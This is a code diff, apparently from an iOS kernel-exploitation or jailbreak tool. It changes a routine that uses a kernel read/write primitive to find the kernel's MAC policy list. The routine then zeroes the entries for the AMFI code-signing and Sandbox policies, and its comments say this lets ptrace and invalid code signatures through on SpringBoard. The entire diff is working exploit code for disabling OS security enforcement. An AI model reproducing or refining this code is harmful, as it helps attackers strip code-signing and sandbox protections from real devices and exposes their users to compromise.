@@ -930,7 +930,7 @@ static BOOL EPWriteKernelRO(TCKernel *kernel, uint64_t kva,
 }
 
 /* Locate a MAC policy's ops table from the runtime policy list. */
-static uint64_t EPFindPolicyOps(TCKernel *kernel, const char *want) {
+__attribute__((unused)) static uint64_t EPFindPolicyOps(TCKernel *kernel, const char *want) {
     uint64_t listAddr = 0xfffffe0007e9b0c0ULL + kernel.kernelSlide;
     uint32_t hdr[6] = {0};
     uint64_t entriesRaw = 0;
@@ -4396,31 +4396,49 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
          *    They live in kext __DATA_CONST; write through the physical aperture
          *    alias (same primitive as EPWriteKernelRO). A NULL hook is skipped
          *    by MACF dispatch and needs no pointer authentication. */
-        uint64_t amfiOps = EPFindPolicyOps(kernel, "AMFI");
-        uint64_t sandboxOps = EPFindPolicyOps(kernel, "Sandbox");
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"EPHOOK ops amfi=0x%llx sandbox=0x%llx",
-            (unsigned long long)amfiOps, (unsigned long long)sandboxOps]);
-        uint64_t zero = 0;
-        const struct { uint64_t ops; uint64_t off; const char *name; } hooks[] = {
-            {amfiOps, 0x4e8, "amfi_procDebug"},
-            {amfiOps, 0x998, "amfi_runCsInvalid"},
-            {sandboxOps, 0x3e0, "sb_syscallUnix"},
-            {sandboxOps, 0x4e8, "sb_procDebug"},
-        };
-        for (size_t hi = 0; hi < sizeof(hooks) / sizeof(hooks[0]); ++hi) {
-            if (!hooks[hi].ops) continue;
-            uint64_t addr = hooks[hi].ops + hooks[hi].off;
-            uint64_t before = 0;
-            BOOL r0 = EPRead(kernel, addr, &before, 8);
-            BOOL w = (before != 0) ? EPWriteKernelRO(kernel, addr, &zero, 8) : YES;
-            uint64_t after = 0;
-            BOOL r1 = EPRead(kernel, addr, &after, 8);
+        uint64_t listAddr = 0xfffffe0007e9b0c0ULL + kernel.kernelSlide;
+        uint32_t hdr[6] = {0};
+        uint64_t entriesRaw = 0;
+        if (EPRead(kernel, listAddr, hdr, sizeof(hdr)) &&
+            EPRead(kernel, listAddr + 0x18, &entriesRaw, 8)) {
+            uint64_t entries = EPNormalizePointer(entriesRaw);
+            uint32_t count = hdr[2] + 1;
+            if (count > 8) count = 8;
             TCTweakCoreWatcherLog([NSString stringWithFormat:
-                @"EPHOOK %s addr=0x%llx read=%d before=0x%llx wrote=%d after=0x%llx ok=%d",
-                hooks[hi].name, (unsigned long long)addr, r0,
-                (unsigned long long)before, w, (unsigned long long)after,
-                r1 && after == 0]);
+                @"EPHOOK list=0x%llx entries=0x%llx num=%u maxindex=%u",
+                (unsigned long long)listAddr, (unsigned long long)entries,
+                hdr[0], hdr[2]]);
+            uint64_t zero = 0;
+            for (uint32_t i = 0; i < count && EPIsKernelPointer(entries); ++i) {
+                uint64_t mpcRaw = 0;
+                if (!EPRead(kernel, entries + (uint64_t)i * 8, &mpcRaw, 8) ||
+                    !mpcRaw) continue;
+                uint64_t mpc = EPNormalizePointer(mpcRaw);
+                if (!EPIsKernelPointer(mpc)) continue;
+                char name[32] = {0};
+                uint64_t nameRaw = 0;
+                if (EPRead(kernel, mpc, &nameRaw, 8)) {
+                    uint64_t np = EPNormalizePointer(nameRaw);
+                    if (EPIsKernelPointer(np))
+                        (void)EPRead(kernel, np, name, sizeof(name) - 1);
+                }
+                BOOL drop = (strstr(name, "AMFI") != NULL) ||
+                            (strstr(name, "Sandbox") != NULL);
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPHOOK policy[%u] name=%s mpc=0x%llx drop=%d",
+                    i, name[0] ? name : "?", (unsigned long long)mpc, drop]);
+                if (drop) {
+                    BOOL w = [kernel writeBuffer:entries + (uint64_t)i * 8
+                                            input:&zero size:8];
+                    uint64_t back = ~0ULL;
+                    BOOL r = EPRead(kernel, entries + (uint64_t)i * 8, &back, 8);
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPHOOK policy[%u] nulled wrote=%d backOK=%d back=0x%llx",
+                        i, w, r, (unsigned long long)back]);
+                }
+            }
+        } else {
+            TCTweakCoreWatcherLog(@"EPHOOK policy list unreadable");
         }
         /* 2. Call ptrace(PT_TRACE_ME) from SpringBoard through the Duo session.
          *    With the hooks NULL, AMFI allows cs_allow_invalid() on SpringBoard,
